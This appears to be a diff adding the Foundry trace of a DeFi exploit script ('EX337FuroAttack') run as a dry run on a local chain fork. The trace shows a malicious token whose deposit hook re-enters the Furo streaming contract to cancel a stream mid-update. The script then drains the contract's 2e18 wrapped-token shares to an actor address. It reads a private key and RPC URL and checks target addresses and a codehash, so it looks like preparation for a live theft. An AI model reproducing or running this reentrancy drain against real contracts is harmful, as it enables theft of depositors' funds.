@@ -1,0 +1,114 @@
+EX-337 preflight (NO-GO): chain=core (1116) block=41763739 FuroStream=0x33d91116e0370970444B0281AB117e161fEbFcdD
+  codehash=0xefa0af19ec839db3be64513b2676781287457e9346971fe187fecf1882068979 wrapped=0x40375C92d9FAf44d2f9db9Bd9ba41a3317a2404f shares=2000000000000000000 expectedShares=2000000000000000000
+DRY-RUN local fork simulation only (no broadcast).
+Compiling 1 files with Solc 0.8.20
+Solc 0.8.20 finished in 1.11s
+Compiler run successful!
+Traces:
+  [1311611] EX337FuroAttack::run()
+    ├─ [0] VM::envOr("DRY_RUN", 1) [staticcall]
+    │   └─ ← [Return] <env var value>
+    ├─ [0] VM::envOr("TARGET_CHAIN", "core") [staticcall]
+    │   └─ ← [Return] <env var value>
+    ├─ [0] VM::envOr("PRIVATE_KEY", 0) [staticcall]
+    │   └─ ← [Return] <env var value>
+    ├─ [0] VM::envOr("FORK_BLOCK", 0) [staticcall]
+    │   └─ ← [Return] <env var value>
+    ├─ [0] VM::envString("RPC_URL") [staticcall]
+    │   └─ ← [Return] <env var value>
+    ├─ [0] VM::createSelectFork("<rpc url>")
+    │   └─ ← [Return] 1
+    ├─ [2829] 0x1400feFD6F9b897970f00Df6237Ff2B8b27Dc82C::balanceOf(0x40375C92d9FAf44d2f9db9Bd9ba41a3317a2404f, 0x33d91116e0370970444B0281AB117e161fEbFcdD) [staticcall]
+    │   └─ ← [Return] 2000000000000000000 [2e18]
+    ├─ [722535] → new FuroExploit@0x5aAdFB43eF8dAF45DD80F4676345b7676f1D70e3
+    │   ├─ [182624] → new MaliciousToken@0xd9003177dC465aAA89e20678675dca7FA5f5CAD5
+    │   │   └─ ← [Return] 912 bytes of code
+    │   └─ ← [Return] 1923 bytes of code
+    ├─ [395663] FuroExploit::prepare(2000000000000000000 [2e18])
+    │   ├─ [250] 0x33d91116e0370970444B0281AB117e161fEbFcdD::bentoBox() [staticcall]
+    │   │   └─ ← [Return] 0x1400feFD6F9b897970f00Df6237Ff2B8b27Dc82C
+    │   ├─ [29481] 0x1400feFD6F9b897970f00Df6237Ff2B8b27Dc82C::setMasterContractApproval(FuroExploit: [0x5aAdFB43eF8dAF45DD80F4676345b7676f1D70e3], 0x33d91116e0370970444B0281AB117e161fEbFcdD, true, 0, 0x0000000000000000000000000000000000000000000000000000000000000000, 0x0000000000000000000000000000000000000000000000000000000000000000)
+    │   │   ├─ emit LogSetMasterContractApproval(param0: 0x33d91116e0370970444B0281AB117e161fEbFcdD, param1: FuroExploit: [0x5aAdFB43eF8dAF45DD80F4676345b7676f1D70e3], param2: true)
+    │   │   └─ ← [Stop]
+    │   ├─ [22589] MaliciousToken::setHook(FuroExploit: [0x5aAdFB43eF8dAF45DD80F4676345b7676f1D70e3], false)
+    │   │   └─ ← [Stop]
+    │   ├─ [200281] 0x33d91116e0370970444B0281AB117e161fEbFcdD::createStream(FuroExploit: [0x5aAdFB43eF8dAF45DD80F4676345b7676f1D70e3], MaliciousToken: [0xd9003177dC465aAA89e20678675dca7FA5f5CAD5], 1798606798 [1.798e9], 1798606898 [1.798e9], 1000000 [1e6], false)
+    │   │   ├─ [54850] 0x1400feFD6F9b897970f00Df6237Ff2B8b27Dc82C::deposit(MaliciousToken: [0xd9003177dC465aAA89e20678675dca7FA5f5CAD5], FuroExploit: [0x5aAdFB43eF8dAF45DD80F4676345b7676f1D70e3], 0x33d91116e0370970444B0281AB117e161fEbFcdD, 1000000 [1e6], 0)
+    │   │   │   ├─ [203] MaliciousToken::totalSupply() [staticcall]
+    │   │   │   │   └─ ← [Return] 1000000000000000000000000 [1e24]
+    │   │   │   ├─ [680] MaliciousToken::transferFrom(FuroExploit: [0x5aAdFB43eF8dAF45DD80F4676345b7676f1D70e3], 0x1400feFD6F9b897970f00Df6237Ff2B8b27Dc82C, 1000000 [1e6])
+    │   │   │   │   └─ ← [Return] true
+    │   │   │   ├─ emit LogDeposit(param0: MaliciousToken: [0xd9003177dC465aAA89e20678675dca7FA5f5CAD5], param1: FuroExploit: [0x5aAdFB43eF8dAF45DD80F4676345b7676f1D70e3], param2: 0x33d91116e0370970444B0281AB117e161fEbFcdD, param3: 1000000 [1e6], param4: 1000000 [1e6])
+    │   │   │   └─ ← [Return] 0x00000000000000000000000000000000000000000000000000000000000f424000000000000000000000000000000000000000000000000000000000000f4240
+    │   │   ├─ emit Transfer(_from: 0x0000000000000000000000000000000000000000, _to: FuroExploit: [0x5aAdFB43eF8dAF45DD80F4676345b7676f1D70e3], _tokenId: 1002)
+    │   │   ├─ emit CreateStream(param0: 1238855306557180955383458638378939619701025000149 [1.238e48], param1: 0x00000000000000000000000000000000000003EA, param2: FuroExploit: [0x5aAdFB43eF8dAF45DD80F4676345b7676f1D70e3], param3: FuroExploit: [0x5aAdFB43eF8dAF45DD80F4676345b7676f1D70e3], param4: 1000000 [1e6], param5: 1798606798 [1.798e9], param6: 1798606898 [1.798e9], param7: false)
+    │   │   └─ ← [Return] 1002, 1000000 [1e6]
+    │   ├─ [689] MaliciousToken::setHook(FuroExploit: [0x5aAdFB43eF8dAF45DD80F4676345b7676f1D70e3], true)
+    │   │   └─ ← [Stop]
+    │   ├─ [86094] 0x33d91116e0370970444B0281AB117e161fEbFcdD::updateStream(1002, 2000000000000000000 [2e18], 0, false)
+    │   │   ├─ [31279] 0x1400feFD6F9b897970f00Df6237Ff2B8b27Dc82C::deposit(MaliciousToken: [0xd9003177dC465aAA89e20678675dca7FA5f5CAD5], FuroExploit: [0x5aAdFB43eF8dAF45DD80F4676345b7676f1D70e3], 0x33d91116e0370970444B0281AB117e161fEbFcdD, 2000000000000000000 [2e18], 0)
+    │   │   │   ├─ [23364] MaliciousToken::transferFrom(FuroExploit: [0x5aAdFB43eF8dAF45DD80F4676345b7676f1D70e3], 0x1400feFD6F9b897970f00Df6237Ff2B8b27Dc82C, 2000000000000000000 [2e18])
+    │   │   │   │   ├─ [21968] FuroExploit::onDeposit()
+    │   │   │   │   │   ├─ [21180] 0x33d91116e0370970444B0281AB117e161fEbFcdD::cancelStream(1002, false)
+    │   │   │   │   │   │   ├─ [7618] 0x1400feFD6F9b897970f00Df6237Ff2B8b27Dc82C::withdraw(MaliciousToken: [0xd9003177dC465aAA89e20678675dca7FA5f5CAD5], 0x33d91116e0370970444B0281AB117e161fEbFcdD, FuroExploit: [0x5aAdFB43eF8dAF45DD80F4676345b7676f1D70e3], 0, 0)
+    │   │   │   │   │   │   │   ├─ [440] MaliciousToken::transfer(FuroExploit: [0x5aAdFB43eF8dAF45DD80F4676345b7676f1D70e3], 0)
+    │   │   │   │   │   │   │   │   └─ ← [Return] true
+    │   │   │   │   │   │   │   ├─ emit LogWithdraw(param0: MaliciousToken: [0xd9003177dC465aAA89e20678675dca7FA5f5CAD5], param1: 0x33d91116e0370970444B0281AB117e161fEbFcdD, param2: FuroExploit: [0x5aAdFB43eF8dAF45DD80F4676345b7676f1D70e3], param3: 0, param4: 0)
+    │   │   │   │   │   │   │   └─ ← [Return] 0x00000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000
+    │   │   │   │   │   │   ├─ [7389] 0x1400feFD6F9b897970f00Df6237Ff2B8b27Dc82C::withdraw(MaliciousToken: [0xd9003177dC465aAA89e20678675dca7FA5f5CAD5], 0x33d91116e0370970444B0281AB117e161fEbFcdD, FuroExploit: [0x5aAdFB43eF8dAF45DD80F4676345b7676f1D70e3], 0, 1000000 [1e6])
+    │   │   │   │   │   │   │   ├─ [440] MaliciousToken::transfer(FuroExploit: [0x5aAdFB43eF8dAF45DD80F4676345b7676f1D70e3], 1000000 [1e6])
+    │   │   │   │   │   │   │   │   └─ ← [Return] true
+    │   │   │   │   │   │   │   ├─ emit LogWithdraw(param0: MaliciousToken: [0xd9003177dC465aAA89e20678675dca7FA5f5CAD5], param1: 0x33d91116e0370970444B0281AB117e161fEbFcdD, param2: FuroExploit: [0x5aAdFB43eF8dAF45DD80F4676345b7676f1D70e3], param3: 1000000 [1e6], param4: 1000000 [1e6])
+    │   │   │   │   │   │   │   └─ ← [Return] 0x00000000000000000000000000000000000000000000000000000000000f424000000000000000000000000000000000000000000000000000000000000f4240
+    │   │   │   │   │   │   ├─  emit topic 0: 0xb76e70514ce71ea8144278de4cb58afc6c323447436371f6fe49e145ffdc540b
+    │   │   │   │   │   │   │        topic 1: 0x00000000000000000000000000000000000000000000000000000000000003ea
+    │   │   │   │   │   │   │        topic 2: 0x00000000000000000000000000000000000000000000000000000000000f4240
+    │   │   │   │   │   │   │        topic 3: 0x0000000000000000000000000000000000000000000000000000000000000000
+    │   │   │   │   │   │   │           data: 0x000000000000000000000000d9003177dc465aaa89e20678675dca7fa5f5cad50000000000000000000000000000000000000000000000000000000000000000
+    │   │   │   │   │   │   └─ ← [Return] 1000000 [1e6], 0
+    │   │   │   │   │   └─ ← [Stop]
+    │   │   │   │   └─ ← [Return] true
+    │   │   │   ├─ emit LogDeposit(param0: MaliciousToken: [0xd9003177dC465aAA89e20678675dca7FA5f5CAD5], param1: FuroExploit: [0x5aAdFB43eF8dAF45DD80F4676345b7676f1D70e3], param2: 0x33d91116e0370970444B0281AB117e161fEbFcdD, param3: 2000000000000000000 [2e18], param4: 2000000000000000000 [2e18])
+    │   │   │   └─ ← [Return] 0x0000000000000000000000000000000000000000000000001bc16d674ec800000000000000000000000000000000000000000000000000001bc16d674ec80000
+    │   │   ├─ [8054] 0x1400feFD6F9b897970f00Df6237Ff2B8b27Dc82C::transfer(0x0000000000000000000000000000000000000000, 0x33d91116e0370970444B0281AB117e161fEbFcdD, FuroExploit: [0x5aAdFB43eF8dAF45DD80F4676345b7676f1D70e3], 0)
+    │   │   │   ├─ emit LogTransfer(param0: 0x0000000000000000000000000000000000000000, param1: 0x33d91116e0370970444B0281AB117e161fEbFcdD, param2: FuroExploit: [0x5aAdFB43eF8dAF45DD80F4676345b7676f1D70e3], param3: 0)
+    │   │   │   └─ ← [Stop]
+    │   │   ├─  emit topic 0: 0x9e2386766b478abaf84b870cc94441fee88f4a0d3ab18b96e523f193a695f3a1
+    │   │   │        topic 1: 0x00000000000000000000000000000000000000000000000000000000000003ea
+    │   │   │        topic 2: 0x0000000000000000000000000000000000000000000000001bc16d674ec80000
+    │   │   │        topic 3: 0x0000000000000000000000000000000000000000000000000000000000000000
+    │   │   │           data: 0x0000000000000000000000000000000000000000000000000000000000000000
+    │   │   └─ ← [Return] 2000000000000000000 [2e18]
+    │   └─ ← [Stop]
+    ├─ [0] VM::warp(1798606800 [1.798e9])
+    │   └─ ← [Return]
+    ├─ [0] VM::roll(41763741 [4.176e7])
+    │   └─ ← [Return]
+    ├─ [115360] FuroExploit::execute(2000000000000000000 [2e18], 0x0000000000000000000000000000000000Beef01)
+    │   ├─ [88370] 0x33d91116e0370970444B0281AB117e161fEbFcdD::withdrawFromStream(1002, 2000000000000000000 [2e18], 0x0000000000000000000000000000000000Beef01, false, 0x)
+    │   │   ├─ [66803] 0x1400feFD6F9b897970f00Df6237Ff2B8b27Dc82C::withdraw(0x0000000000000000000000000000000000000000, 0x33d91116e0370970444B0281AB117e161fEbFcdD, 0x0000000000000000000000000000000000Beef01, 0, 2000000000000000000 [2e18])
+    │   │   │   ├─ [14108] 0x40375C92d9FAf44d2f9db9Bd9ba41a3317a2404f::withdraw(2000000000000000000 [2e18])
+    │   │   │   │   ├─ [55] 0x1400feFD6F9b897970f00Df6237Ff2B8b27Dc82C::receive{value: 2000000000000000000}()
+    │   │   │   │   │   └─ ← [Stop]
+    │   │   │   │   ├─ emit Withdrawal(src: 0x1400feFD6F9b897970f00Df6237Ff2B8b27Dc82C, wad: 2000000000000000000 [2e18])
+    │   │   │   │   └─ ← [Stop]
+    │   │   │   ├─ [0] 0x0000000000000000000000000000000000Beef01::receive{value: 2000000000000000000}()
+    │   │   │   │   └─ ← [Stop]
+    │   │   │   ├─ emit LogWithdraw(param0: 0x40375C92d9FAf44d2f9db9Bd9ba41a3317a2404f, param1: 0x33d91116e0370970444B0281AB117e161fEbFcdD, param2: 0x0000000000000000000000000000000000Beef01, param3: 2000000000000000000 [2e18], param4: 2000000000000000000 [2e18])
+    │   │   │   └─ ← [Return] 0x0000000000000000000000000000000000000000000000001bc16d674ec800000000000000000000000000000000000000000000000000001bc16d674ec80000
+    │   │   ├─  emit topic 0: 0x8deda66e5f5ef6c43f45734b544b27efe7fe2cd80a4b7fbf5c789aa69c024818
+    │   │   │        topic 1: 0x00000000000000000000000000000000000000000000000000000000000003ea
+    │   │   │        topic 2: 0x0000000000000000000000000000000000000000000000001bc16d674ec80000
+    │   │   │        topic 3: 0x0000000000000000000000000000000000000000000000000000000000beef01
+    │   │   │           data: 0x00000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000
+    │   │   └─ ← [Return] 2000000000000000000 [2e18], 0x0000000000000000000000000000000000Beef01
+    │   └─ ← [Stop]
+    ├─ [2829] 0x1400feFD6F9b897970f00Df6237Ff2B8b27Dc82C::balanceOf(0x40375C92d9FAf44d2f9db9Bd9ba41a3317a2404f, 0x33d91116e0370970444B0281AB117e161fEbFcdD) [staticcall]
+    │   └─ ← [Return] 0
+    ├─ [0] VM::envOr("TARGET_CHAIN", "core") [staticcall]
+    │   └─ ← [Return] <env var value>
+    ├─ emit AttackDryRun(chain: "core", actor: 0x0000000000000000000000000000000000Beef01, exploit: FuroExploit: [0x5aAdFB43eF8dAF45DD80F4676345b7676f1D70e3], shares: 2000000000000000000 [2e18], furoSharesBefore: 2000000000000000000 [2e18], furoSharesAfter: 0, payoutDelta: 2000000000000000000 [2e18], dryRun: true)
+    └─ ← [Stop]
+
+
+Script ran successfully.
